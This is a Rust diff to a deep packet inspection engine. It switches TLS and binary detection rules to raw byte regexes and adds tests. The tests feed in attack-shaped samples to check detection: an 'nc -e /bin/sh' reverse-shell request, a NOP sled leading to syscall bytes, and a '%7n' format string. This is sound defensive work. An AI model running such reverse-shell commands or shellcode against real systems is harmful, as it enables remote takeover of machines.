@@ -85,10 +85,18 @@ enum RuleClass {
     Tls,
 }
 
+/// How a rule's pattern is compiled. Tls-class rules must match raw bytes:
+/// cipher IDs like \xc0\x11 contain bytes >= 0x80 that from_utf8_lossy
+/// replaces with U+FFFD, so a str regex can never see them.
+enum CompiledPattern {
+    Text(Regex),
+    Bytes(regex::bytes::Regex),
+}
+
 /// Compiled detection rule
 struct CompiledRule {
     name: String,
-    pattern: Regex,
+    pattern: CompiledPattern,
     severity: ThreatSeverity,
     description: String,
     class: RuleClass,
@@ -126,6 +134,20 @@ pub struct DpiEngine {
 
 /// Seconds a detected IP is suppressed from repeated threat reports.
 const REPORT_SUPPRESS_SECS: u64 = 60;
+
+/// Short loggable form of matched bytes: literal when printable, hex when not.
+fn hex_snippet(bytes: &[u8]) -> String {
+    if bytes.iter().all(|b| matches!(b, 0x20..=0x7e)) {
+        String::from_utf8_lossy(&bytes[..bytes.len().min(100)]).into_owned()
+    } else {
+        bytes
+            .iter()
+            .take(50)
+            .map(|b| format!("{:02x}", b))
+            .collect::<Vec<_>>()
+            .join(" ")
+    }
+}
 
 impl DpiEngine {
     /// Create a new DPI engine
@@ -215,15 +237,28 @@ impl DpiEngine {
             .expect("Default DPI rules must be valid TOML")
     }
 
-    /// Compile DpiPattern slice into CompiledRules
+    /// Compile DpiPattern slice into CompiledRules. Tls- and Binary-class
+    /// rules are compiled as byte regexes with Unicode off, so \xNN escapes
+    /// match raw bytes (including >= 0x80, which from_utf8_lossy destroys —
+    /// a str regex never saw a \x90 NOP sled or a \xc0 cipher ID).
     fn compile_dpi_patterns(patterns: &[DpiPattern], class: RuleClass) -> Result<Vec<CompiledRule>> {
         patterns
             .iter()
             .filter_map(|p| {
-                match Regex::new(&p.pattern) {
-                    Ok(regex) => Some(Ok(CompiledRule {
+                let compiled = match class {
+                    RuleClass::Tls | RuleClass::Binary => {
+                        regex::bytes::Regex::new(&format!("(?-u:{})", p.pattern))
+                            .map(CompiledPattern::Bytes)
+                            .map_err(|e| e.to_string())
+                    }
+                    RuleClass::Text => Regex::new(&p.pattern)
+                        .map(CompiledPattern::Text)
+                        .map_err(|e| e.to_string()),
+                };
+                match compiled {
+                    Ok(pattern) => Some(Ok(CompiledRule {
                         name: p.name.clone(),
-                        pattern: regex,
+                        pattern,
                         severity: ThreatSeverity::from(p.severity.as_str()),
                         description: p.description.clone(),
                         class,
@@ -310,32 +345,36 @@ impl DpiEngine {
         };
 
         let text_like = Self::is_mostly_printable(inspect_data);
-        let cipher_str = Self::tls_client_hello_ciphers(inspect_data)
-            .map(String::from_utf8_lossy);
+        let tls_ciphers = Self::tls_client_hello_ciphers(inspect_data);
 
         // Convert to string for regex matching (lossy for binary data)
         let payload_str = String::from_utf8_lossy(inspect_data);
 
         for rule in &self.rules {
-            let haystack: &str = match rule.class {
-                RuleClass::Text => {
+            let matched: Option<String> = match (&rule.pattern, rule.class) {
+                (CompiledPattern::Text(re), _) => {
                     if !text_like {
                         continue;
                     }
-                    &payload_str
+                    re.find(&payload_str)
+                        .map(|m| m.as_str().chars().take(100).collect())
                 }
-                RuleClass::Binary => &payload_str,
-                RuleClass::Tls => match &cipher_str {
-                    Some(s) => s,
-                    None => continue,
-                },
+                // TLS cipher rules run only on the raw ClientHello cipher list
+                (CompiledPattern::Bytes(re), RuleClass::Tls) => {
+                    let Some(ciphers) = tls_ciphers else { continue };
+                    re.find(ciphers).map(|m| hex_snippet(m.as_bytes()))
+                }
+                // Binary rules (shellcode, custom patterns) run on raw bytes
+                (CompiledPattern::Bytes(re), _) => {
+                    re.find(inspect_data).map(|m| hex_snippet(m.as_bytes()))
+                }
             };
-            if let Some(m) = rule.pattern.find(haystack) {
+            if let Some(matched_data) = matched {
                 matches.push(ThreatMatch {
                     rule_name: rule.name.clone(),
                     severity: rule.severity,
                     description: rule.description.clone(),
-                    matched_data: m.as_str().chars().take(100).collect(),
+                    matched_data,
                 });
             }
         }
@@ -741,7 +780,7 @@ mod tests {
             detect_xss: true,
             detect_cmdi: true,
             detect_path_traversal: true,
-            detect_shellcode: false,
+            detect_shellcode: true,
             detect_protocol_anomaly: true,
             ..Default::default()
         };
@@ -750,13 +789,111 @@ mod tests {
         let mut payload: Vec<u8> = (0u8..=255).cycle().take(1024).collect();
         payload.extend_from_slice(b"$(J8!)");
         payload.extend_from_slice(&[0x00, 0x00, 0x00, 0x18, 0xc0, 0x11]);
+        // bare x86 opcodes and "%7n" occur by chance in compressed data: they
+        // banned Fastly CDN IPs serving crates.io and rules.emergingthreats.net
+        payload.extend_from_slice(&[0x0f, 0x05, 0xcd, 0x80, 0xff, 0xe4]);
+        payload.extend_from_slice(b"%7n");
 
         let matches = engine.inspect_payload(&payload);
         assert!(
             matches.is_empty(),
-            "binary payload must not match text/TLS rules: {:?}",
+            "binary payload must not match text/TLS/opcode rules: {:?}",
             matches.iter().map(|m| &m.rule_name).collect::<Vec<_>>()
         );
+    }
+
+    #[test]
+    fn test_shellcode_detected_behind_nop_sled() {
+        let config = DpiConfig {
+            enabled: true,
+            detect_sqli: false,
+            detect_xss: false,
+            detect_cmdi: false,
+            detect_path_traversal: false,
+            detect_shellcode: true,
+            detect_protocol_anomaly: false,
+            ..Default::default()
+        };
+        let engine = DpiEngine::new(config).unwrap();
+
+        // NOP sled straight into a syscall: real injected-payload shape
+        let mut payload = vec![0x41u8; 64];
+        payload.extend_from_slice(&[0x90; 16]);
+        payload.extend_from_slice(&[0x31, 0xc0, 0x0f, 0x05]); // xor eax,eax; syscall
+        let matches = engine.inspect_payload(&payload);
+        assert!(
+            matches.iter().any(|m| m.rule_name == "shellcode_x86_common"),
+            "NOP sled + syscall should be detected: {:?}",
+            matches.iter().map(|m| &m.rule_name).collect::<Vec<_>>()
+        );
+        assert!(
+            matches.iter().any(|m| m.rule_name == "shellcode_nop_sled"),
+            "raw \\x90 NOP sled should be detected (dead before byte regexes): {:?}",
+            matches.iter().map(|m| &m.rule_name).collect::<Vec<_>>()
+        );
+    }
+
+    #[test]
+    fn test_reverse_shell_rule_needs_word_boundaries() {
+        let config = DpiConfig {
+            enabled: true,
+            detect_sqli: false,
+            detect_xss: false,
+            detect_cmdi: true,
+            detect_path_traversal: false,
+            detect_shellcode: false,
+            detect_protocol_anomaly: false,
+            ..Default::default()
+        };
+        let engine = DpiEngine::new(config).unwrap();
+
+        // Ordinary intel-API JSON: "sh" inside words plus a later "exec" banned
+        // ip-api.com before word boundaries were added
+        let json = br#"{"status":"success","isp":"Sharktech","org":"Fresh exec systems LLC","query":"1.2.3.4"}"#;
+        let matches = engine.inspect_payload(json);
+        assert!(
+            matches.iter().all(|m| m.rule_name != "cmdi_reverse_shell"),
+            "plain JSON must not look like a reverse shell: {:?}",
+            matches.iter().map(|m| &m.rule_name).collect::<Vec<_>>()
+        );
+
+        // A real reverse-shell invocation must still match
+        let attack = b"GET /?c=nc -e /bin/sh 10.0.0.1 4444 HTTP/1.1\r\n";
+        let matches = engine.inspect_payload(attack);
+        assert!(
+            matches.iter().any(|m| m.rule_name == "cmdi_reverse_shell"),
+            "nc -e reverse shell should be detected: {:?}",
+            matches.iter().map(|m| &m.rule_name).collect::<Vec<_>>()
+        );
+    }
+
+    #[test]
+    fn test_custom_pattern_still_matches_as_bytes() {
+        let config = DpiConfig {
+            enabled: true,
+            detect_sqli: false,
+            detect_xss: false,
+            detect_cmdi: false,
+            detect_path_traversal: false,
+            detect_shellcode: false,
+            detect_protocol_anomaly: false,
+            custom_patterns: vec![DpiPattern {
+                name: "exfil-test".to_string(),
+                pattern: "EXFILTEST-[0-9]+".to_string(),
+                severity: "critical".to_string(),
+                description: "Lab exfiltration marker".to_string(),
+            }],
+            ..Default::default()
+        };
+        let engine = DpiEngine::new(config).unwrap();
+
+        let matches = engine.inspect_payload(b"stolen data EXFILTEST-12345 end");
+        assert!(
+            matches.iter().any(|m| m.rule_name == "exfil-test"),
+            "custom text pattern must still match via byte regex: {:?}",
+            matches.iter().map(|m| &m.rule_name).collect::<Vec<_>>()
+        );
+        assert_eq!(matches[0].matched_data, "EXFILTEST-12345");
     }
 
     #[test]
@@ -784,12 +921,15 @@ mod tests {
             matches.iter().map(|m| &m.rule_name).collect::<Vec<_>>()
         );
 
-        // A ClientHello offering the NULL cipher (0x0000) must still be caught
+        // A ClientHello offering the NULL cipher (0x0000) must still be
+        // caught, and so must a cipher whose ID has a byte >= 0x80
+        // (0xC011, ECDHE-RSA-RC4-SHA): those bytes never survive
+        // from_utf8_lossy, so only a byte regex can see them.
         let mut body = vec![0x03, 0x03]; // client_version
         body.extend_from_slice(&[0u8; 32]); // random
         body.push(0); // session_id length
-        body.extend_from_slice(&[0x00, 0x04]); // cipher_suites length
-        body.extend_from_slice(&[0x00, 0x00, 0x00, 0x2f]); // NULL + AES128-SHA
+        body.extend_from_slice(&[0x00, 0x06]); // cipher_suites length
+        body.extend_from_slice(&[0x00, 0x00, 0xc0, 0x11, 0x00, 0x2f]); // NULL + RC4 + AES128-SHA
         body.push(1); // compression methods length
         body.push(0); // null compression
         let mut hs = vec![0x01, 0x00, 0x00, body.len() as u8];
@@ -801,6 +941,11 @@ mod tests {
         assert!(
             matches.iter().any(|m| m.rule_name == "tls_null_cipher"),
             "NULL cipher in ClientHello should be detected: {:?}",
+            matches.iter().map(|m| &m.rule_name).collect::<Vec<_>>()
+        );
+        assert!(
+            matches.iter().any(|m| m.rule_name == "tls_rc4_cipher"),
+            "high-byte RC4 cipher ID should be detected: {:?}",
             matches.iter().map(|m| &m.rule_name).collect::<Vec<_>>()
         );
     }
